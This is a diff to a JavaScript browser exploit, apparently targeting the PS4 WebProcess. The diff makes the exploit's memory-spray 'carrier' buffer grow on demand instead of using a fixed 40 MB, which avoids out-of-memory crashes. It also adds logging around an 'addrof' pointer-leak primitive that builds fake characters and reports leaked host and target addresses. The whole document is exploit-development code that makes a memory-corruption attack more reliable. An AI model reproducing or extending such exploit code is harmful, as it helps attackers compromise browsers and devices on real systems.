@@ -13,7 +13,11 @@ const FUNCTION_BYTES = 0x20;
 const NATIVE_EXECUTABLE_BYTES = 0x38;
 const HOLDER_BYTES = 0x40;
 
-const CARRIER_SLOTS = (function () {
+// Low-memory carrier: start at 400k slots (3.2 MB), grow on demand if a
+// capture needs more source coverage, never above the measured cap (5000000
+// default). The old fixed 5,000,000 slots = 40 MB made the PS4 WebProcess
+// OOM on roughly every other page load.
+const CARRIER_CAP = (function () {
     try {
         const q = new URLSearchParams(location.search).get("slots");
         const n = q ? parseInt(q, 10) : 0;
@@ -21,7 +25,16 @@ const CARRIER_SLOTS = (function () {
     } catch (e) { }
     return 5000000;
 })();
-const CARRIER_BYTES = CARRIER_SLOTS * 8;
+let CARRIER_SLOTS = Math.min(CARRIER_CAP, 400000);
+let CARRIER_BYTES = CARRIER_SLOTS * 8;
+
+function growCarrier(minSlots) {
+    if (CARRIER_SLOTS >= CARRIER_CAP) return false;
+    if (minSlots > CARRIER_CAP) return false;
+    CARRIER_SLOTS = Math.min(CARRIER_CAP, Math.max(minSlots, CARRIER_SLOTS * 4));
+    CARRIER_BYTES = CARRIER_SLOTS * 8;
+    return true;
+}
 const CAPTURE_DELAY_MS = 50;
 const COMPOSE_DELAY_MS = 100;
 
@@ -1053,13 +1066,19 @@ function beginComposition() {
         && plausibleCell(a1) && plausibleCell(b1);
     const fakeChars = copiedLength >= 8 ? copiedLength - 8 : 0;
     const sourceCovered = fakeChars * 2 <= CARRIER_BYTES;
+    const requiredSourceBytes = fakeChars * 2;
+    const minimumSlots = Math.ceil(requiredSourceBytes / 8);
 
     emit("ADDROF-RETURNED", REVISION);
+    emit("ADDROF-COVERAGE", `chars=${copiedLength}-need=${requiredSourceBytes}`
+        + `-have=${CARRIER_BYTES}-minSlots=${minimumSlots}`);
     emit("ADDROF-COPY", `chars=${copiedLength}-source-covered=${sourceCovered}`);
     emit("ADDROF-POINTERS", `HOST=${hex(a0)}-TARGET=${hex(b0)}`
         + `-HOST2=${hex(a1)}-TARGET2=${hex(b1)}`);
 
     if (!(repeated && distinct && plausible && sourceCovered)) {
+        if (!sourceCovered && growCarrier(minimumSlots))
+            emit("CARRIER-GROW", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
         finishEarlySafeAttempt("ADDROF-FAIL",
             `repeat=${repeated}-distinct=${distinct}`
             + `-plausible=${plausible}-covered=${sourceCovered}`,
